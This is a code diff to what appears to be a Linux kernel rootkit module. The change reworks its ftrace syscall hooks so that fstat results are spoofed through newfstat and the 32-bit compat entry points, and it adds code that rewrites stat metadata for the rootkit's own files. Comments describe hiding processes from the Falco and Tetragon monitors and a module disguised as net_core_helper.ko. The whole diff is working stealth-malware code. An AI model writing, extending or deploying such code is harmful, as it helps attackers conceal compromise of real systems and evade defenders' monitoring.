@@ -2,6 +2,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_stat.h"
+#include "../include/boot_camouflage.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_directory_def.h"
 
@@ -20,6 +21,9 @@ static asmlinkage long (*orig_openat32_compat)(const struct pt_regs *);
 static asmlinkage long (*orig_openat2)(const struct pt_regs *);
 static asmlinkage long (*orig_fstat)(const struct pt_regs *);
 static asmlinkage long (*orig_fstat32)(const struct pt_regs *);
+static notrace asmlinkage long hook_fstat(const struct pt_regs *regs);
+static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs);
+static asmlinkage long (*orig_openat)(const struct pt_regs *);
 static asmlinkage long (*orig_execve)(const struct pt_regs *);
 static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
@@ -206,66 +210,40 @@ static asmlinkage long hook_openat2(const struct pt_regs *regs)
     return orig_openat2(regs);
 }
 
-static notrace asmlinkage long hook_fstat(const struct pt_regs *regs)
+static notrace void bc_fix_fstat_user(void __user *ubuf, bool compat)
 {
-    int fd = (int)regs->di;
-    long ret;
-    struct fd f;
-    struct file *fp;
-    int i;
-
-    ret = orig_fstat(regs);
-    if (ret != 0)
-        return ret;
-
-    f = fdget(fd);
-    fp = NCH_FD_FILE(f);
-    if (!fp) {
-        fdput(f);
-        return ret;
-    }
-    if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
-        const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; nch_patterns[i]; i++) {
-            if (ci_contains(name, nch_patterns[i])) {
-                fdput(f);
-                return -EBADF;
-            }
+#if defined(CONFIG_X86_64) || defined(CONFIG_ARM64) || defined(CONFIG_RISCV)
+    if (!ubuf)
+        return;
+    /* Heap, not stack: this runs from an ftrace-hooked syscall frame, and
+     * HARDENED_USERCOPY rejects stack objects in copy_*_user on some
+     * kernels (same reason adjust_user_stat_nlink() kmallocs). */
+    if (!compat) {
+        struct stat *st = kmalloc(sizeof(*st), GFP_ATOMIC);
+        if (!st)
+            return;
+        if (copy_from_user(st, ubuf, sizeof(*st)) == 0 &&
+            bc_stat_hit(st->st_ino, st->st_dev)) {
+            bc_stat_fix(st);
+            if (copy_to_user(ubuf, st, sizeof(*st)) != 0)
+                pr_debug_ratelimited("[net] fstat copy_to_user failed\n");
         }
-    }
-    fdput(f);
-    return ret;
-}
-
-static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs)
-{
-    int fd = (int)regs->bx;
-    long ret;
-    struct fd f;
-    struct file *fp;
-    int i;
-
-    ret = orig_fstat32(regs);
-    if (ret != 0)
-        return ret;
-
-    f = fdget(fd);
-    fp = NCH_FD_FILE(f);
-    if (!fp) {
-        fdput(f);
-        return ret;
-    }
-    if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
-        const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; nch_patterns[i]; i++) {
-            if (ci_contains(name, nch_patterns[i])) {
-                fdput(f);
-                return -EBADF;
-            }
+        kfree(st);
+    } else {
+        struct compat_stat *cs = kmalloc(sizeof(*cs), GFP_ATOMIC);
+        if (!cs)
+            return;
+        if (copy_from_user(cs, ubuf, sizeof(*cs)) == 0 &&
+            bc_stat_hit(cs->st_ino, cs->st_dev)) {
+            bc_stat_fix_compat(cs);
+            if (copy_to_user(ubuf, cs, sizeof(*cs)) != 0)
+                pr_debug_ratelimited("[net] fstat32 copy_to_user failed\n");
         }
+        kfree(cs);
     }
-    fdput(f);
-    return ret;
+#else
+    (void)ubuf; (void)compat;
+#endif
 }
 
 /* hook_execve_precheck — pre-hide processes that exec .cache_ files.
@@ -344,8 +322,13 @@ static struct ftrace_hook hooks[] = {
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
     HOOK("__x64_sys_openat2",     hook_openat2,     &orig_openat2),
 #endif
-    HOOK("__x64_sys_fstat",       hook_fstat,        &orig_fstat),
-    HOOK("__ia32_sys_fstat",      hook_fstat32,      &orig_fstat32),
+    /* fstat(2) dispatches to newfstat on x86_64 (measured: __x64_sys_fstat
+     * gets 0 hits while os.fstat() runs), so the fd-path spoof hooks here. */
+    HOOK("__x64_sys_newfstat",    hook_fstat,        &orig_fstat),
+    HOOK("__ia32_sys_newfstat",   hook_fstat32,      &orig_fstat32),
+    /* With CONFIG_IA32_EMULATION the compat table dispatches 32-bit
+     * newfstat here, not to __ia32_sys_newfstat. */
+    HOOK("__ia32_compat_sys_newfstat", hook_fstat32, &orig_fstat32),
     /* Pre-hide .cache_ execve before Falco/Tetragon tracepoints fire */
     HOOK("__x64_sys_execve",      hook_execve,       &orig_execve),
     HOOK("__x64_sys_execveat",    hook_execveat,     &orig_execveat),
@@ -359,6 +342,33 @@ static struct ftrace_hook hooks[] = {
  * (P6). See docs/KPROBE_BACKEND.md. */
 static struct ftrace_hook hooks[0];
 #endif
+
+/* fstat(2) on x86_64 is dispatched to __x64_sys_newfstat, not
+ * __x64_sys_fstat: a kprobe on the latter never fires (measured: 0 hits
+ * while py os.fstat() runs), and a kprobe is not needed anyway because
+ * newfstat IS an ftrace site.
+ *
+ * Only the metadata is repaired here — deliberately NOT the pattern
+ * denylist the path hooks enforce: returning -EBADF on the fd path makes
+ * every tool that fstats one of our files fail (writing a bundle member
+ * named net_core_helper.ko returned EBADF to tarfile). */
+static notrace asmlinkage long hook_fstat(const struct pt_regs *regs)
+{
+    long ret = orig_fstat(regs);
+
+    if (ret == 0)
+        bc_fix_fstat_user((void __user *)regs->si, false);
+    return ret;
+}
+
+static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs)
+{
+    long ret = orig_fstat32(regs);
+
+    if (ret == 0)
+        bc_fix_fstat_user((void __user *)regs->cx, true);
+    return ret;
+}
 
 notrace int hiding_open_init(void)
 {
